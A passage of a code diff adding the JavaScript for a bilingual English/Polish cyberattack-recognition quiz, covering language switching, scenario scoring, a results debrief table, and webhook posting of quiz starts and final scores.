+          body: JSON.stringify(payload)
+        });
+      } catch (e) {
+        console.warn('Webhook failed:', e);
+      }
+    }
+    function escapeHtml(str) {
+      return String(str)
+        .replaceAll('&','&amp;')
+        .replaceAll('<','&lt;')
+        .replaceAll('>','&gt;')
+        .replaceAll('"','&quot;')
+        .replaceAll("'",'&#039;');
+    }
+    function truncateText(htmlString, max=140){
+      const tmp = document.createElement('div');
+      tmp.innerHTML = htmlString;
+      const text = tmp.textContent || tmp.innerText || '';
+      return text.length > max ? text.slice(0,max-1) + '…' : text;
+    }
+
+    // ===== Language switching =====
+    function switchLanguage(lang) {
+      currentLang = lang;
+
+      // toggle language blocks
+      document.querySelectorAll('.lang').forEach(el => el.classList.add('hidden'));
+      document.querySelectorAll('.lang-' + lang).forEach(el => el.classList.remove('hidden'));
+
+      // active button style
+      document.querySelectorAll('#language-toggle button').forEach(btn => btn.classList.remove('active-lang'));
+      const activeBtn = document.querySelector(`#language-toggle button[onclick="switchLanguage('${lang}')"]`);
+      if (activeBtn) activeBtn.classList.add('active-lang');
+
+      setCallsignPlaceholder();
+      setGender(selectedGender);
+      showCallSignErrors(false);
+      syncStartButton();
+    }
+
+    // ===== Events =====
+    callSignInput.addEventListener('input', () => {
+      callSignInput.value = callSignInput.value.toUpperCase(); // optional enforce upper
+      showCallSignErrors(false);
+      syncStartButton();
+    });
+    callSignInput.addEventListener('keydown', (e) => {
+      if (e.key === 'Enter' && validCallSign(callSignInput.value)) startGame();
+    });
+
+    // ===== Quiz flow =====
+    function startGame() {
+      const entered = (callSignInput.value || "").trim();
+      if (!validCallSign(entered)) {
+        showCallSignErrors(true);
+        syncStartButton();
+        return;
+      }
+      callSign = entered;
+
+      // Log quiz_started
+      postToWebhook({
+        event: 'quiz_started',
+        timestamp_utc: nowISO(),
+        callSign, language: currentLang, gender: selectedGender,
+        client: getClientMeta()
+      });
+
+      answerLog.length = 0; // reset
+      shuffleScenarios(scenarios);
+      currentIndex = 0;
+      score = 0;
+      document.getElementById("start-screen").classList.add("hidden");
+      document.getElementById("quiz-container").classList.remove("hidden");
+      document.getElementById("language-toggle").classList.add("hidden");
+      loadScenario();
+    }
+
+    function loadScenario() {
+      const scenario = scenarios[currentIndex];
+      const lang = currentLang;
+      attempts = 0;
+
+      document.getElementById("scenario").innerHTML = scenario.text[lang];
+      document.getElementById("answers").innerHTML = "";
+      document.getElementById("feedback").classList.add("hidden");
+      document.getElementById("continueBtn").classList.add("hidden");
+
+      const correctAnswer = scenario.answer[lang];
+      const localizedAttackTypes = attackTypes[lang];
+      const incorrectOptions = localizedAttackTypes.filter(type => type !== correctAnswer);
+      const shuffledIncorrect = incorrectOptions.sort(() => 0.5 - Math.random()).slice(0, 9);
+      const mixedOptions = [...shuffledIncorrect, correctAnswer].sort(() => 0.5 - Math.random());
+
+      mixedOptions.forEach(type => {
+        const btn = document.createElement("button");
+        btn.className = "cyber-button";
+        btn.innerText = type;
+        btn.onclick = () => handleAnswer(type, correctAnswer, scenario.debrief[lang]);
+        document.getElementById("answers").appendChild(btn);
+      });
+    }
+
+    function handleAnswer(selected, correct, debrief) {
+      attempts++;
+      const buttons = document.querySelectorAll("#answers .cyber-button");
+      const feedback = document.getElementById("feedback");
+      const continueBtn = document.getElementById("continueBtn");
+
+      buttons.forEach(btn => {
+        if (btn.innerText === selected) {
+          btn.disabled = true;
+          btn.style.opacity = "0.5";
+          btn.style.border = selected === correct ? "2px solid #00ff99" : "2px solid #ff5555";
+        }
+      });
+
+      if (selected === correct) {
+        const earned = attempts === 1 ? 100 : attempts === 2 ? 50 : 25;
+        score += earned;
+        feedback.innerHTML = `<p>${currentLang === "ua" ? `Dobrze! (+${earned})` : `Correct! (+${earned})`}</p><p>${debrief}</p>`;
+        feedback.classList.remove("hidden");
+        continueBtn.classList.remove("hidden");
+        buttons.forEach(btn => btn.disabled = true);
+
+        // Log final attempt for this question
+        const q = scenarios[currentIndex];
+        answerLog.push({
+          index: currentIndex + 1,
+          questionText: q.text[currentLang],
+          correctAnswer: q.answer[currentLang],
+          userAnswer: selected,
+          attempts: attempts,
+          earned: earned,
+          isCorrect: true
+        });
+      } else if (attempts >= 3) {
+        feedback.innerHTML = `<p>${currentLang === "ua" ? "Niepoprawnie. Przechodzimy dalej." : "No correct answer. Moving on."}</p><p>${debrief}</p>`;
+        feedback.classList.remove("hidden");
+        continueBtn.classList.remove("hidden");
+        buttons.forEach(btn => btn.disabled = true);
+
+        // Log as incorrect after 3 failed attempts
+        const q = scenarios[currentIndex];
+        answerLog.push({
+          index: currentIndex + 1,
+          questionText: q.text[currentLang],
+          correctAnswer: q.answer[currentLang],
+          userAnswer: selected,
+          attempts: attempts,
+          earned: 0,
+          isCorrect: false
+        });
+      }
+    }
+
+    function nextQuestion() {
+      currentIndex++;
+      if (currentIndex >= scenarios.length) {
+        showFinalScore();
+      } else {
+        loadScenario();
+      }
+    }
+
+    function showFinalScore() {
+      document.getElementById("quiz-container").classList.add("hidden");
+      const result = document.getElementById("final-score");
+      const lang = currentLang;
+      let title, image;
+
+      if (score >= 1850) {
+        title = lang === 'en' ? "You are a DFP warrior. Level - Warlock" : "Jesteś wojownikiem cyfrowego frontu. Poziom – Wiedźmin";
+        image = selectedGender === "male" ? "male1.jpg" : "female1.jpg";
+      } else if (score >= 1200) {
+        title = lang === 'en' ? "You are a DFP warrior. Level - Ranger" : "Jesteś wojownikiem cyfrowego frontu. Poziom – Husarz";
+        image = selectedGender === "male" ? "male2.jpg" : "female2.jpg";
+      } else {
+        title = lang === 'en' ? "You are a DFP warrior. Level - Rookie" : "Jesteś wojownikiem cyfrowego frontu. Poziom – Giermek";
+        image = selectedGender === "male" ? "male3.jpg" : "female3.jpg";
+      }
+
+      const callSignLine = lang === 'en'
+        ? `<p><strong>Call sign:</strong> ${escapeHtml(callSign)}</p>`
+        : `<p><strong>Znak wywoławczy:</strong> ${escapeHtml(callSign)}</p>`;
+
+      // Build debrief table
+      const total = answerLog.length;
+      const correctCount = answerLog.filter(a => a.isCorrect).length;
+      const incorrectCount = total - correctCount;
+
+      const headers = (lang === 'en')
+        ? { debrief: 'Debrief', q: 'Question', your: 'Your Answer', correct: 'Correct Answer', att: 'Attempts', pts: 'Points', status: 'Status', submit: 'Submit' }
+        : { debrief: 'Podsumowanie', q: 'Pytanie', your: 'Twoja odpowiedź', correct: 'Poprawna odpowiedź', att: 'Prób', pts: 'Punkty', status: 'Status', submit: 'Wyślij' };
+
+      const rows = answerLog.map(a => {
+        const qTxt = truncateText(a.questionText, 160);
+        const status = a.isCorrect
+          ? `<span class="pill ok">${lang === 'en' ? 'Correct' : 'Poprawnie'}</span>`
+          : `<span class="pill bad">${lang === 'en' ? 'Incorrect' : 'Błąd'}</span>`;
+        return `
+          <tr>
+            <td class="muted">${a.index}</td>
+            <td>${escapeHtml(qTxt)}</td>
+            <td>${escapeHtml(a.userAnswer || '-')}</td>
+            <td>${escapeHtml(a.correctAnswer)}</td>
+            <td>${a.attempts}</td>
+            <td>${a.earned}</td>
+            <td>${status}</td>
+          </tr>
+        `;
+      }).join('');
+
+      const table = `
+        <div class="debrief-wrap">
+          <h3>${headers.debrief}</h3>
+          <p class="muted">${lang === 'en'
+            ? `Total: ${total} • Correct: ${correctCount} • Incorrect: ${incorrectCount}`
+            : `Łącznie: ${total} • Poprawne: ${correctCount} • Błędne: ${incorrectCount}`}</p>
+          <div style="overflow:auto;">
+            <table class="debrief">
+              <thead>
+                <tr>
+                  <th>#</th>
+                  <th>${headers.q}</th>
+                  <th>${headers.your}</th>
+                  <th>${headers.correct}</th>
+                  <th>${headers.att}</th>
+                  <th>${headers.pts}</th>
+                  <th>${headers.status}</th>
+                </tr>
+              </thead>
+              <tbody>${rows}</tbody>
+            </table>
+          </div>
+          <div style="text-align:center;margin-top:1rem;">
+            <button id="submitBtn" class="cyber-button">${headers.submit}</button>
+          </div>
+        </div>
+      `;
+
+      result.classList.remove("hidden");
+      result.innerHTML = `
+        <h2>${lang === 'en' ? `You scored ${score}` : `Zdobyłeś ${score} punktów`}</h2>
+        ${callSignLine}
+        <h3>${title}</h3>
+        <img src="${image}" alt="Result Image" style="max-width:300px;margin-top:15px;border:2px solid #38bdf8;border-radius:10px;" onerror="this.style.display='none';">
+        ${table}
+      `;
+
+      // Wire Submit button -> webhook
+      const submitBtn = document.getElementById('submitBtn');
+      submitBtn.addEventListener('click', () => {
+        submitBtn.disabled = true;
+        submitBtn.textContent = (lang === 'en') ? 'Submitting…' : 'Wysyłanie…';
+
+        const payload = {
+          event: 'final_score',
+          timestamp_utc: nowISO(),
+          callSign: callSign,
+          score: score,
+          language: currentLang,
+          gender: selectedGender,
+          totalQuestions: scenarios.length,
+          answers: answerLog.map(a => ({
+            index: a.index,
+            question: truncateText(a.questionText, 400),
+            correctAnswer: a.correctAnswer,
+            userAnswer: a.userAnswer,
+            attempts: a.attempts,
+            earned: a.earned,
+            isCorrect: a.isCorrect
+          })),
+          client: getClientMeta()
+        };
+
+        postToWebhook(payload)
+          .then(() => {
+            submitBtn.textContent = (lang === 'en') ? 'Submitted' : 'Wysłano';
+          })
+          .catch(() => {
+            submitBtn.disabled = false;
+            submitBtn.textContent = (lang === 'en') ? 'Retry Submit' : 'Spróbuj ponownie';
+          });
+      });
+    }
+
+    // ===== Init =====
+    setCallsignPlaceholder();
+    syncStartButton();
+  </script>
+</body>
+</html>
